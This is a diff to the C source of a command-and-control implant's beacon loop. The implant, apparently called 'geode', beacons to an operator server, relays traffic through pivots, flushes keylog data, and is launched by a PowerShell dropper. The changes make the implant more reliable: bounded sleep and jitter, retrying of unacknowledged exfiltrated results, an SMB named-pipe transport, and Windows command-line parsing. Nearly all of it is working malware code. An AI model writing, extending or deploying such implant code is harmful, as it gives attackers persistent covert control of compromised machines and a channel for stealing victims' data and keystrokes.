@@ -52,6 +52,20 @@
 #ifndef HALITE_DNS_DOMAIN
 #define HALITE_DNS_DOMAIN ""
 #endif
+/* SMB payloads carry a pipe path rather than a TCP host/port. Accept the
+ * server's explicit pipe define while retaining HALITE_HOST as a fallback
+ * for hand-built payloads and older builders. */
+#ifndef HALITE_PIPE
+#if defined(HALITE_PIPE_PATH)
+#define HALITE_PIPE HALITE_PIPE_PATH
+#elif defined(HALITE_SMB_PIPE)
+#define HALITE_PIPE HALITE_SMB_PIPE
+#elif defined(HALITE_PIPE_NAME)
+#define HALITE_PIPE HALITE_PIPE_NAME
+#else
+#define HALITE_PIPE HALITE_HOST
+#endif
+#endif
 /* Kill date (the server bakes the payload's kill_date in as UTC-midnight
  * epoch seconds): once the wall clock reaches it the implant exits cleanly.
  * 0 = no kill date. */
@@ -71,11 +85,19 @@
 #include "transport.h"
 #include "util.h"
 
-#include <stdarg.h>
 #include <stdlib.h>
 #include <string.h>
 
 static implant_config g_cfg;
+
+/* Server-supplied beacon timing is clamped on receipt AND on use: a
+ * huge u32 sleep/jitter used to overflow the signed jitter product
+ * (UB) and wrap the DWORD-millisecond conversion, collapsing the sleep
+ * to the one-second floor. The caps keep every intermediate inside
+ * int64 and the millisecond cast inside a DWORD. */
+#define BEACON_SLEEP_MAX_SECONDS (30u * 24u * 3600u) /* 30 days */
+#define BEACON_JITTER_MAX_PCT    1000u               /* 10x the base */
+
 static int g_local_sleep = HALITE_SLEEP;
 static int g_local_jitter = HALITE_JITTER;
 
@@ -92,6 +114,17 @@ typedef struct {
 static queued_result *g_pending_results = NULL;
 static size_t g_pending_count = 0;
 static size_t g_pending_cap = 0;
+
+/* What the LAST-BUILT check-in frame actually carried. The pending queue
+ * is only cleared for the records the server acknowledged: a
+ * fit-to-budget ladder that dropped trailing results (or clipped os_info
+ * away) keeps those records queued for the next exchange instead of
+ * freeing them as "delivered". Set by build_checkin_body / pending_put /
+ * relay_put; consumed by clear_pending / pivot_ack_relays on ack. */
+static size_t g_sent_results = 0;
+static int g_sent_os_info = 0;
+static uint64_t g_sent_relay_ids[PIVOT_MAX_SLOTS];
+static size_t g_sent_relay_count = 0;
 
 /* Identity (hostname, process, etc.) attached to check-ins. Collected at
  * startup so the first check-in initializes the agent record; re-collected
@@ -126,19 +159,51 @@ static struct {
  * restart retries chunked uploads (comment on the define). */
 static int g_upload_unsupported = 0;
 
+/* Clamps a server/baked sleep interval (seconds) into the sane range. */
+static int sleep_seconds_clamp(uint32_t v)
+{
+    if (v > BEACON_SLEEP_MAX_SECONDS) {
+        v = BEACON_SLEEP_MAX_SECONDS;
+    }
+    return v < 1 ? 1 : (int)v;
+}
+
+/* Clamps a server/baked jitter percentage. */
+static int jitter_pct_clamp(uint32_t v)
+{
+    return v > BEACON_JITTER_MAX_PCT ? (int)BEACON_JITTER_MAX_PCT : (int)v;
+}
+
 static void sleep_with_jitter(int base, int jitter_pct)
 {
-    int span = base * jitter_pct / 100;
-    int extra = 0;
-    if (span > 0) {
-        extra = (rand() % (2 * span + 1)) - span;
+    if (base < 1) {
+        base = 1;
     }
-    int total = base + extra;
+    jitter_pct = jitter_pct_clamp((uint32_t)(jitter_pct < 0 ? 0 : jitter_pct));
+    /* 64-bit intermediates: the signed base*jitter product used to be
+     * able to overflow (UB) on server-supplied values, and the
+     * millisecond conversion used to wrap. */
+    int64_t span = (int64_t)base * jitter_pct / 100;
+    int64_t extra = 0;
+    if (span > 0) {
+        /* rand() is 15-bit: fold two draws so the jitter range stays
+         * uniform instead of skewing negative past 32767. */
+        int64_t range = 2 * span + 1;
+        unsigned long r = (unsigned long)rand() * 32768UL +
+                          (unsigned long)rand();
+        extra = (int64_t)(r % (unsigned long)range) - span;
+    }
+    int64_t total = (int64_t)base + extra;
     if (total < 1) {
         total = 1;
     }
-    debug_log("sleeping %ds", total);
-    sleep_current()->sleep_ms((DWORD)total * 1000);
+    /* The DWORD-millisecond cast: clamp before converting. */
+    const int64_t ms_cap = 0xFFFFFFFFll / 1000;
+    if (total > ms_cap) {
+        total = ms_cap;
+    }
+    debug_log("sleeping %llds", (long long)total);
+    sleep_current()->sleep_ms((DWORD)(total * 1000));
 }
 
 /* Copies *rec* (one serialized result record) into the pending queue. */
@@ -287,8 +352,18 @@ static int os_info_put(wire_writer *w, size_t clip)
 static int pending_put(wire_writer *w, size_t rec_clip, size_t os_clip,
                        size_t keep)
 {
+    /* Record what this frame ACTUALLY carries: only these leading
+     * records (and os_info, when emitted) may be cleared on ack. */
+    if (keep > g_pending_count) {
+        keep = g_pending_count;
+    }
+    g_sent_results = keep;
+    g_sent_os_info = 0;
     if (os_info_put(w, os_clip) != 0) {
         return -1;
+    }
+    if (os_clip && g_pending_os_info.len) {
+        g_sent_os_info = 1;
     }
     for (size_t i = 0; i < keep && i < g_pending_count; i++) {
         const queued_result *qr = &g_pending_results[i];
@@ -509,24 +584,44 @@ static void apply_upload_ack(int have_ack, int complete, int have_received,
 }
 
 /*
- * Beacon->beacon pivot (docs/protocol.md "Pivoting"): every QUEUED child
- * frame from a running pivot listener rides the check-in as a CI_RELAY
- * record (REL_ID + the complete frame, header included). The frame buffers
- * are pivot-owned and copied into the body here; they survive until the
- * carrying check-in is acknowledged (pivot_clear_relays on ack), so a
- * failed send just re-rides the next check-in.
+ * Beacon->beacon pivot (docs/protocol.md "Pivoting"): QUEUED child frames
+ * from a running pivot listener ride the check-in as CI_RELAY records
+ * (REL_ID + the complete frame, header included) - but only those that
+ * fit the exchange's REMAINING budget (budget == 0: unlimited transport,
+ * bounded by PIVOT_RELAY_TOTAL_MAX so the parent's whole frame stays
+ * under the server's 16 MiB raw-TCP body cap). A relay that does not fit
+ * is skipped: it stays queued and rides the next check-in instead of
+ * failing the parent's entire exchange. The frame buffers are
+ * pivot-owned and copied into the body here; they survive until the
+ * carrying check-in is acknowledged (pivot_ack_relays on ack, exactly
+ * for the relay ids recorded here), so a failed send just re-rides.
  */
-static int relay_put(wire_writer *w)
+static int relay_put(wire_writer *w, size_t budget)
 {
     pivot_relay_ref refs[PIVOT_MAX_SLOTS];
     size_t n = pivot_relay_refs(refs);
+    /* One relay record: CI_RELAY begin (tag + u32 len) + REL_ID
+     * (tag + u32 + u64) + the REL_FRAME TLV header (tag + u32) around
+     * the complete child frame. */
+    const size_t rec_overhead = 5 + 13 + 5;
+    size_t limit = budget > 0 ? budget : PIVOT_RELAY_TOTAL_MAX;
+    g_sent_relay_count = 0;
     for (size_t i = 0; i < n; i++) {
+        size_t rec_len = rec_overhead + refs[i].len;
+        if (w->len + rec_len + WIRE_HEADER_LEN > limit) {
+            debug_log("pivot: relay %llu (%lu bytes) does not fit this "
+                      "exchange; deferring to the next one",
+                      (unsigned long long)refs[i].rel_id,
+                      (unsigned long)refs[i].len);
+            continue;
+        }
         if (wire_begin(w, WIRE_CI_RELAY) != 0 ||
             wire_put_u64(w, WIRE_REL_ID, refs[i].rel_id) != 0 ||
             wire_put_bytes(w, WIRE_REL_FRAME, refs[i].frame, refs[i].len) != 0 ||
             wire_end(w) != 0) {
             return -1;
         }
+        g_sent_relay_ids[g_sent_relay_count++] = refs[i].rel_id;
     }
     return 0;
 }
@@ -542,32 +637,44 @@ static int relay_put(wire_writer *w)
  * reports that the frame is an upload slice. With no upload in flight and
  * the whole queue still oversized, result values fall back to clipping
  * ("...[truncated]"). HTTP is unlimited and never clips.
+ *
+ * final (the kill task's report-only check-in): never (re)start an upload
+ * and carry the queue as a normal frame - an in-flight partial upload is
+ * abandoned (the server dedupes uploads by offset, so a later restart
+ * simply re-sends it).
  */
-static uint8_t *build_checkin_body(size_t *out_len, int *upload_mode)
+static uint8_t *build_checkin_body(size_t *out_len, int *upload_mode, int final)
 {
     const implant_transport *tp = transport_current();
     size_t budget = tp->request_limit ? tp->request_limit() : 0;
     if (upload_mode) {
         *upload_mode = 0;
     }
+    g_sent_results = 0;
+    g_sent_os_info = 0;
+    g_sent_relay_count = 0;
 
     /* An in-flight upload owns the exchange: identity + the next slice
      * only. os_info and the rest of the queue ride the next normal
      * check-in, once the server holds the whole result. A budget too
      * small for any slice falls back to the clip passes below. */
     if (g_upload.active) {
-        size_t flen = 0;
-        uint8_t *frame = build_upload_body(budget, &flen);
-        if (frame) {
-            if (upload_mode) {
-                *upload_mode = 1;
+        if (final) {
+            upload_free(); /* the final frame carries the queue verbatim */
+        } else {
+            size_t flen = 0;
+            uint8_t *frame = build_upload_body(budget, &flen);
+            if (frame) {
+                if (upload_mode) {
+                    *upload_mode = 1;
+                }
+                if (out_len) {
+                    *out_len = flen;
+                }
+                return frame;
             }
-            if (out_len) {
-                *out_len = flen;
-            }
-            return frame;
+            upload_free();
         }
-        upload_free();
     }
 
     /* First pass: everything, verbatim. */
@@ -583,8 +690,8 @@ static uint8_t *build_checkin_body(size_t *out_len, int *upload_mode)
      * the largest pending result instead of clipping the message away -
      * the FULL result gets through, slice by slice. The clip/drop passes
      * below remain as the fallback for servers that never ack uploads
-     * (g_upload_unsupported). */
-    if (budget > 0 && w.len + WIRE_HEADER_LEN > budget &&
+     * (g_upload_unsupported). The final (kill) frame never uploads. */
+    if (!final && budget > 0 && w.len + WIRE_HEADER_LEN > budget &&
         !g_upload_unsupported && start_upload()) {
         size_t flen = 0;
         uint8_t *frame = build_upload_body(budget, &flen);
@@ -638,8 +745,10 @@ static uint8_t *build_checkin_body(size_t *out_len, int *upload_mode)
             }
         }
         /* Pathological queues: drop trailing results until the frame
-         * fits. (They ride the NEXT exchange only if the server acked
-         * without them - the operator re-runs the task.) */
+         * fits. The dropped records STAY QUEUED (pending_put records
+         * how many records the frame actually carries; clear_pending
+         * frees only those on ack), so they ride the next exchange -
+         * they are not silently deleted as "delivered". */
         size_t keep = g_pending_count;
         int dropped = 0;
         while (w.len + WIRE_HEADER_LEN > budget && keep > 0) {
@@ -654,17 +763,17 @@ static uint8_t *build_checkin_body(size_t *out_len, int *upload_mode)
             }
         }
         if (dropped > 0) {
-            debug_log("dropped %d queued result(s) to fit the %s budget",
+            debug_log("deferred %d queued result(s) to the next exchange "
+                      "to fit the %s budget",
                       dropped, tp->name);
         }
     }
 
     /* Beacon->beacon pivot: queued child frames ride the normal check-in
-     * (added after the fit-to-budget ladder - the ladder sizes the result
-     * payload; relays are appended verbatim. HTTP is unlimited; on a
-     * budgeted transport an oversized relay simply fails this exchange
-     * and re-rides the next one). */
-    if (relay_put(&w) != 0) {
+     * AFTER the fit-to-budget ladder (the ladder sizes the result
+     * payload); relay_put appends only the relays that fit the budget
+     * that is left and defers the rest to the next exchange. */
+    if (relay_put(&w, budget) != 0) {
         xfree(w.buf);
         return NULL;
     }
@@ -674,14 +783,28 @@ static uint8_t *build_checkin_body(size_t *out_len, int *upload_mode)
     return frame;
 }
 
-/* Drops everything that was (now certainly) acknowledged by the server. */
+/* Drops the pending state the server ACTUALLY acknowledged: only the
+ * leading g_sent_results records rode the acked frame (a fit-to-budget
+ * ladder that deferred trailing results keeps them queued for the next
+ * exchange) and os_info only when the frame carried it. */
 static void clear_pending(void)
 {
-    for (size_t i = 0; i < g_pending_count; i++) {
+    size_t sent = g_sent_results;
+    if (sent > g_pending_count) {
+        sent = g_pending_count;
+    }
+    for (size_t i = 0; i < sent; i++) {
         xfree(g_pending_results[i].rec);
     }
-    g_pending_count = 0;
-    sb_free(&g_pending_os_info);
+    for (size_t i = sent; i < g_pending_count; i++) {
+        g_pending_results[i - sent] = g_pending_results[i];
+    }
+    g_pending_count -= sent;
+    g_sent_results = 0;
+    if (g_sent_os_info) {
+        sb_free(&g_pending_os_info);
+    }
+    g_sent_os_info = 0;
 }
 
 /* Serializes a task_result as the INNER record of a WIRE_CI_RESULT TLV
@@ -716,22 +839,35 @@ static int result_to_record(const task_result *r, wire_writer *w)
     return 0;
 }
 
+/* The first server error of the process is surfaced on the console even
+ * in release builds (a bare payload that only debug_logs it is a silent
+ * black hole); later ones stay in the debug log. */
+static int g_error_surfaced = 0;
+
 /*
  * Parses the check-in response frame: beacon timing, the issued identity
  * (first check-in), dispatched tasks, upload acks and error strings.
  * Task records are copied out (wire_task_parse) so they outlive *resp;
  * the caller releases them with wire_task_free + xfree. Returns 0 on a
  * well-formed RESPONSE frame, -1 on anything else (fields already
- * applied stay applied).
+ * applied stay applied). *error_out (may be NULL) receives 1 when the
+ * frame carried an RS_ERROR record: the server's explicit failure
+ * signal, which makes the check-in a NON-acknowledgement on every
+ * transport (TCP/DNS carry no HTTP-like status - the raw frame alone
+ * used to ack error frames and free results the server never took).
  */
 static int handle_checkin_response(const transport_response *resp,
-                                   wire_task **tasks_out, size_t *ntasks_out)
+                                   wire_task **tasks_out, size_t *ntasks_out,
+                                   int *error_out)
 {
     if (tasks_out) {
         *tasks_out = NULL;
     }
     if (ntasks_out) {
         *ntasks_out = 0;
+    }
+    if (error_out) {
+        *error_out = 0;
     }
     if (!resp || !resp->body) {
         return -1;
@@ -770,7 +906,7 @@ static int handle_checkin_response(const transport_response *resp,
             uint32_t v;
             rc = wire_get_u32(val, val_len, &v);
             if (rc == 0) {
-                g_local_sleep = (int)v;
+                g_local_sleep = sleep_seconds_clamp(v);
             }
             break;
         }
@@ -778,7 +914,7 @@ static int handle_checkin_response(const transport_response *resp,
             uint32_t v;
             rc = wire_get_u32(val, val_len, &v);
             if (rc == 0) {
-                g_local_jitter = (int)v;
+                g_local_jitter = jitter_pct_clamp(v);
             }
             break;
         }
@@ -882,15 +1018,23 @@ static int handle_checkin_response(const transport_response *resp,
             break;
         }
         case WIRE_RS_ERROR:
-#ifdef HALITE_DEBUG
             {
                 char *msg = wire_dup_str(val, val_len);
                 if (msg) {
                     debug_log("server: %s", msg);
+                    if (!g_error_surfaced) {
+                        g_error_surfaced = 1;
+                        char line[600];
+                        pic_snprintf(line, sizeof(line),
+                                     "geode: server error: %s\n", msg);
+                        console_print(line);
+                    }
                     xfree(msg);
                 }
             }
-#endif
+            if (error_out) {
+                *error_out = 1;
+            }
             break;
         default:
             break; /* unknown tag: skipped by length */
@@ -946,11 +1090,8 @@ static int run_delivered_task(const wire_task *t)
 
     /* sleep/kill are handled locally, everything else goes to tasks.c */
     if (t->type == WIRE_TASK_SLEEP) {
-        g_local_sleep = (int)t->seconds;
-        if (g_local_sleep < 1) {
-            g_local_sleep = 1;
-        }
-        g_local_jitter = (int)t->jitter;
+        g_local_sleep = sleep_seconds_clamp(t->seconds);
+        g_local_jitter = jitter_pct_clamp(t->jitter);
         task_result r;
         memset(&r, 0, sizeof(r));
         r.task_id = t->task_id;
@@ -1044,7 +1185,7 @@ static void keylog_auto_flush(void)
 static void config_apply_defaults(void)
 {
     memset(&g_cfg, 0, sizeof(g_cfg));
-    strncpy(g_cfg.host, HALITE_HOST, sizeof(g_cfg.host) - 1);
+    strncpy(g_cfg.host, HALITE_PIPE, sizeof(g_cfg.host) - 1);
     g_cfg.port = HALITE_PORT;
     g_cfg.payload_id = HALITE_PAYLOAD_ID;
     strncpy(g_cfg.agent_id, HALITE_AGENT_ID, sizeof(g_cfg.agent_id) - 1);
@@ -1148,7 +1289,7 @@ static int beacon_loop(void)
         /* ---- check-in ---- */
         size_t body_len = 0;
         int upload_mode = 0;
-        uint8_t *body = build_checkin_body(&body_len, &upload_mode);
+        uint8_t *body = build_checkin_body(&body_len, &upload_mode, 0);
         if (!body) {
             debug_log("out of memory building check-in");
             sleep_current()->sleep_ms(5000);
@@ -1159,10 +1300,6 @@ static int beacon_loop(void)
         int rc = transport_current()->post(&g_cfg, body, body_len,
                                            g_cfg.agent_key, &resp);
         int acknowledged = (rc == 0 && resp.status == 200);
-        if (!acknowledged) {
-            debug_log("check-in failed (rc=%d status=%d), retrying", rc,
-                      resp.status ? resp.status : 0);
-        }
         if (!first_reported) {
             /* One visible line on the FIRST attempt: a bare (non-debug)
              * payload that fails silently is indistinguishable from a
@@ -1181,27 +1318,42 @@ static int beacon_loop(void)
         }
         xfree(body);
 
+        /* Parse the response FIRST: acknowledgement depends on the
+         * VALIDATED response content, not mere frame receipt. A
+         * malformed frame or an RS_ERROR record is a non-acknowledgement
+         * on every transport (TCP/DNS raw frames carry no HTTP-like
+         * status - the server signals failure with RS_ERROR), so the
+         * pending results and relays stay queued for the retry instead
+         * of being freed as "delivered". */
         wire_task *tasks = NULL;
         size_t ntasks = 0;
-        if (acknowledged) {
-            if (!upload_mode) {
-                /* Success: the server now has the pending results. In
-                 * upload mode the uploaded result stays queued until the
-                 * ack says the upload completed (applied with the rest
-                 * of the response below). */
-                clear_pending();
-                /* Same for queued relay frames: they were copied into the
-                 * acked check-in (pivot.c keeps the slot sockets alive
-                 * until their RS_RELAY reply arrives or the sweep reaps
-                 * the orphan). */
-                pivot_clear_relays();
-            }
-            handle_checkin_response(&resp, &tasks, &ntasks);
+        int saw_error = 0;
+        int parsed = handle_checkin_response(&resp, &tasks, &ntasks, &saw_error);
+        int full_ack = acknowledged && parsed == 0 && !saw_error;
+        if (full_ack && !upload_mode) {
+            /* Success: the server now has the pending results the frame
+             * actually carried. In upload mode the uploaded result stays
+             * queued until the ack says the upload completed (applied
+             * with the rest of the response above). */
+            clear_pending();
+            /* Same for the relay frames the frame carried (pivot.c keeps
+             * the slot sockets alive until their RS_RELAY reply arrives
+             * or the sweep reaps the orphan). */
+            pivot_ack_relays(g_sent_relay_ids, g_sent_relay_count);
         }
         /* On failure the pending results stay queued for the next attempt. */
         transport_current()->free_response(&resp);
 
-        if (!acknowledged) {
+        if (!full_ack) {
+            if (!acknowledged) {
+                debug_log("check-in failed (rc=%d status=%d), retrying", rc,
+                          resp.status ? resp.status : 0);
+            } else if (parsed != 0) {
+                debug_log("check-in response malformed, retrying");
+            } else {
+                debug_log("server reported an error frame; results stay "
+                          "queued, retrying");
+            }
             sleep_with_jitter(5, 0);
             continue;
         }
@@ -1226,20 +1378,40 @@ static int beacon_loop(void)
         pivot_sweep();
 
         if (killed) {
-            /* One final report-only check-in carrying the kill result. */
+            /* One final report-only check-in carrying the kill result:
+             * a NORMAL (non-upload) frame - an in-flight chunked upload
+             * would otherwise carry a slice instead of the queue
+             * (build_checkin_body(final=1) abandons the partial upload;
+             * the server dedupes uploads by offset, so a later restart
+             * simply re-sends it). Pending state is cleared only after
+             * a validated acknowledgement, like every other check-in. */
             size_t len2 = 0;
-            uint8_t *body2 = build_checkin_body(&len2, NULL);
+            uint8_t *body2 = build_checkin_body(&len2, NULL, 1);
             if (body2) {
                 transport_response resp2 = {0, NULL, 0};
-                if (transport_current()->post(&g_cfg, body2, len2,
-                                              g_cfg.agent_key,
-                                              &resp2) == 0) {
+                int rc2 = transport_current()->post(&g_cfg, body2, len2,
+                                                    g_cfg.agent_key, &resp2);
+                wire_task *t2 = NULL;
+                size_t n2 = 0;
+                int saw_err2 = 0;
+                int parsed2 = handle_checkin_response(&resp2, &t2, &n2,
+                                                      &saw_err2);
+                for (size_t i = 0; i < n2; i++) {
+                    wire_task_free(&t2[i]);
+                }
+                xfree(t2);
+                if (rc2 == 0 && resp2.status == 200 && parsed2 == 0 &&
+                    !saw_err2) {
                     debug_log("kill reported (status %d)", resp2.status);
+                    clear_pending();
+                    pivot_ack_relays(g_sent_relay_ids, g_sent_relay_count);
+                } else {
+                    debug_log("kill report unacknowledged (rc=%d status=%d)",
+                              rc2, resp2.status);
                 }
                 xfree(body2);
                 transport_current()->free_response(&resp2);
             }
-            clear_pending();
             debug_log("exiting");
             return 0;
         }
@@ -1263,6 +1435,11 @@ static int beacon_loop(void)
  * of GetCommandLineA. Without HALITE_NO_CRT (the native test rig, POSIX
  * libc) it is a classic main(argv).
  */
+
+/* Set by the NO_CRT command-line tokenizer when a token outgrew its
+ * buffer (the native rig's argv never overflows). */
+static int g_cmd_tok_overflow = 0;
+
 static int implant_run(int argc, char **argv)
 {
     if (api_init() != 0) {
@@ -1289,11 +1466,43 @@ static int implant_run(int argc, char **argv)
         strncpy(g_cfg.agent_key, argv[4], sizeof(g_cfg.agent_key) - 1);
     }
     if (argc > 5) {
-        g_cfg.payload_id = atoll(argv[5]);
+        /* Numeric inputs are parsed signed and validated: a negative
+         * atoll used to wrap into a distant-future payload id / kill
+         * epoch instead of being rejected. */
+        long long pid = atoll(argv[5]);
+        if (pid < 0) {
+            char msg[320];
+            pic_snprintf(msg, sizeof(msg),
+                         "geode: warning: negative payload_id '%s' ignored\n",
+                         argv[5]);
+            console_print(msg);
+            pid = 0;
+        }
+        g_cfg.payload_id = (uint64_t)pid;
     }
     /* Kill-epoch override for manual testing (0 clears a baked date). */
     if (argc > 6) {
-        g_cfg.kill_epoch = (uint64_t)atoll(argv[6]);
+        long long ke = atoll(argv[6]);
+        if (ke < 0) {
+            char msg[320];
+            pic_snprintf(msg, sizeof(msg),
+                         "geode: warning: negative kill_epoch '%s' cleared\n",
+                         argv[6]);
+            console_print(msg);
+            ke = 0;
+        }
+        g_cfg.kill_epoch = (uint64_t)ke;
+    }
+    /* An identity is BOTH or NEITHER: agent_id without agent_key (or
+     * the reverse) passed the usage gate but every check-in 401'd -
+     * the server treats a present-but-empty key as wrong. Fall back
+     * to payload-id registration when the pair is incomplete. */
+    if ((g_cfg.agent_id[0] && !g_cfg.agent_key[0]) ||
+        (!g_cfg.agent_id[0] && g_cfg.agent_key[0])) {
+        console_print("geode: warning: agent_id/agent_key must be given "
+                      "as a pair; ignoring the incomplete identity\n");
+        g_cfg.agent_id[0] = '\0';
+        g_cfg.agent_key[0] = '\0';
     }
 
     if ((!g_cfg.agent_id[0] || !g_cfg.agent_key[0]) && g_cfg.payload_id <= 0) {
@@ -1308,38 +1517,132 @@ static int implant_run(int argc, char **argv)
         console_print(msg);
         return 2;
     }
+    if (g_cmd_tok_overflow) {
+        /* Surface it: a silently truncated token would beacon with a
+         * mangled host/id/key instead of failing loudly. */
+        console_print("geode: warning: an overlong command-line token was "
+                      "clipped\n");
+    }
 
     return beacon_loop();
 }
 
 #ifdef HALITE_NO_CRT
-/* Splits the command tail into argv-style tokens (argv[0] = program
- * path). Returns the token count. */
-static int cmd_tokenize(char *cmd, char *argv[], char bufs[][256], int max)
+/*
+ * Splits the command tail into argv-style tokens (argv[0] = program
+ * path) following the Windows command-line quoting rules the C runtime
+ * itself uses (the old whitespace-only splitter broke the PowerShell
+ * dropper whenever the temp path contained spaces, and silently
+ * truncated overlong tokens):
+ *
+ *   - space/tab separate tokens OUTSIDE double quotes; a quoted run is
+ *     one token even when it holds separators ("" is a legal EMPTY
+ *     token - the README's placeholder examples depend on it);
+ *   - a backslash run before a quote: 2k backslashes emit k literal
+ *     backslashes and TOGGLE quoting; 2k+1 emit k backslashes and a
+ *     LITERAL quote; backslashes elsewhere are literal.
+ *
+ * Tokens longer than the buffer are not silently truncated: the tail is
+ * still consumed (so quoting stays balanced) and *overflow reports it -
+ * implant_run warns instead of beaconing with a mangled config value.
+ */
+#define CMD_TOK_MAX 256
+
+static int cmd_tokenize(char *cmd, char *argv[], char bufs[][CMD_TOK_MAX],
+                        int max)
 {
     int n = 0;
+    int in_quote = 0;
     char *p = cmd;
-    while (n < max) {
-        while (*p == ' ' || *p == '\t') {
-            p++;
+    g_cmd_tok_overflow = 0;
+
+    for (;;) {
+        if (!in_quote) {
+            while (*p == ' ' || *p == '\t') {
+                p++;
+            }
+            if (!*p) {
+                break;
+            }
         }
-        if (!*p) {
-            break;
+        if (n >= max) {
+            /* More tokens than we can hold: consume and discard the
+             * rest (quoting still toggled, so the tail stays balanced). */
+            while (*p && (in_quote || (*p != ' ' && *p != '\t'))) {
+                if (*p == '"') {
+                    in_quote = !in_quote;
+                }
+                p++;
+            }
+            g_cmd_tok_overflow = 1;
+            continue;
         }
         char *dst = bufs[n];
         size_t o = 0;
-        while (*p && *p != ' ' && *p != '\t' && o + 1 < sizeof(bufs[0])) {
-            dst[o++] = *p++;
+        int started = 0;
+        while (*p && (started || in_quote || (*p != ' ' && *p != '\t'))) {
+            started = 1;
+            size_t back = 0;
+            while (p[back] == '\\') {
+                back++;
+            }
+            if (p[back] == '"') {
+                /* Backslash run before a quote: see the rule above. */
+                for (size_t i = 0; i < back / 2; i++) {
+                    if (o + 1 < sizeof(bufs[0])) {
+                        dst[o++] = '\\';
+                    } else {
+                        g_cmd_tok_overflow = 1;
+                    }
+                }
+                if (back & 1) {
+                    if (o + 1 < sizeof(bufs[0])) {
+                        dst[o++] = '"';
+                    } else {
+                        g_cmd_tok_overflow = 1;
+                    }
+                    p += back + 1;
+                } else {
+                    in_quote = !in_quote;
+                    p += back + 1;
+                }
+                continue;
+            }
+            if (back) {
+                /* Literal backslash run (not before a quote). */
+                for (size_t i = 0; i < back; i++) {
+                    if (o + 1 < sizeof(bufs[0])) {
+                        dst[o++] = '\\';
+                    } else {
+                        g_cmd_tok_overflow = 1;
+                    }
+                }
+                p += back;
+                continue;
+            }
+            char c = *p++;
+            if (c == '"') {
+                in_quote = !in_quote;
+                continue;
+            }
+            if (o + 1 < sizeof(bufs[0])) {
+                dst[o++] = c;
+            } else {
+                g_cmd_tok_overflow = 1;
+            }
         }
         dst[o] = '\0';
         argv[n++] = dst;
+        if (!*p) {
+            break; /* end of tail (an unbalanced quote has nothing left) */
+        }
     }
     return n;
 }
 
 void exe_entry(void)
 {
-    static char bufs[7][256];
+    static char bufs[7][CMD_TOK_MAX];
     char *argv[7] = {0};
     char *cmd = GetCommandLineA();
     int argc = cmd ? cmd_tokenize(cmd, argv, bufs, 7) : 0;
